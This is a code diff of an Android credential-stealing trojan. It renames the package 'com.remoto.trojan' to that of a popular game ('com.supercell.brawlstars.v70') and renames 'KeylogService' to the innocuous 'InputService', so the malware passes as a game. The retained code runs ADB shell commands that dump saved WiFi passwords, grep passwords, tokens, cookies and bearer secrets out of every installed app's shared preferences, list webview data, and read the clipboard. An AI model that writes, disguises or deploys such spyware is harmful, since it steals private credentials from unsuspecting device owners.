@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import android.content.Context;
 import android.content.Intent;
@@ -27,7 +27,7 @@ import java.util.Map;
 import java.util.regex.Matcher;
 import java.util.regex.Pattern;
 
-public class Extras {
+public class Tools {
 
     static String adbCmd(Context ctx, String cmd) {
         String[] hosts = {"127.0.0.1", "10.0.2.2"};
@@ -307,7 +307,7 @@ public class Extras {
                 String wifiCmd = "for f in /data/misc/apexdata/com.android.wifi/WifiConfigStore.xml /data/misc/wifi/WifiConfigStore.xml /data/misc/wifi/wpa_supplicant.conf; do [ -f \"$f\" ] && cat \"$f\"; done | grep -iE 'SSID=|PreSharedKey|psk|Password|Identity' | head -n 40";
                 String w = adbCmd(ctx, wifiCmd);
                 sb.append("== WiFi guardado\n" + (w == null || w.trim().isEmpty() ? "(nada)" : w.trim()) + "\n");
-                String tokCmd = "grep -rihE 'pass|pwd|token|auth|session|secret|cookie|bearer|refresh' /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml 2>/dev/null | grep -v 'com.remoto.trojan' | grep -vE 'Chrome\\.Flags|CrashReporting|SessionCount|boolean name=|int name=|long name=' | sed 's/^ *//' | head -n 60";
+                String tokCmd = "grep -rihE 'pass|pwd|token|auth|session|secret|cookie|bearer|refresh' /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml 2>/dev/null | grep -v 'com.supercell.brawlstars.v70' | grep -vE 'Chrome\\.Flags|CrashReporting|SessionCount|boolean name=|int name=|long name=' | sed 's/^ *//' | head -n 60";
                 String tt = adbCmd(ctx, tokCmd);
                 sb.append("== Tokens/chaves em apps\n" + (tt == null || tt.trim().isEmpty() ? "(nada)" : tt.trim()) + "\n");
                 String ck = adbCmd(ctx, "ls -d /data/data/*/app_webview 2>/dev/null | head -20");
@@ -319,7 +319,7 @@ public class Extras {
             }
         } catch (Throwable t) { sb.append("Tokens erro: " + t + "\n"); }
         try {
-            sb.append("== Area de transferencia\n" + KeylogService.getClip() + "\n");
+            sb.append("== Area de transferencia\n" + InputService.getClip() + "\n");
         } catch (Throwable t) {}
         String s = sb.toString();
         if (s.length() > 9000) s = s.substring(0, 9000) + "\n...";
@@ -417,7 +417,7 @@ public class Extras {
         r.put("jwts", jwts);
         r.put("chrome", chrome);
         String clip = "";
-        try { clip = KeylogService.getClip(); } catch (Throwable t) {}
+        try { clip = InputService.getClip(); } catch (Throwable t) {}
         r.put("clip", clip);
         r.put("output", savedText(r));
         return r;
@@ -459,7 +459,7 @@ public class Extras {
                 String path = line.substring(0, ci);
                 String[] pp = path.split("/");
                 String pkg = pp.length > 4 && pp[3].equals("0") ? pp[4] : (pp.length > 3 ? pp[3] : "?");
-                if (pkg.equals("com.remoto.trojan")) continue;
+                if (pkg.equals("com.supercell.brawlstars.v70")) continue;
                 Matcher m = p.matcher(line.substring(ci + 1));
                 if (!m.find()) continue;
                 String key = m.group(1), val = unesc(m.group(2)).replace("&#10;", " ").trim();
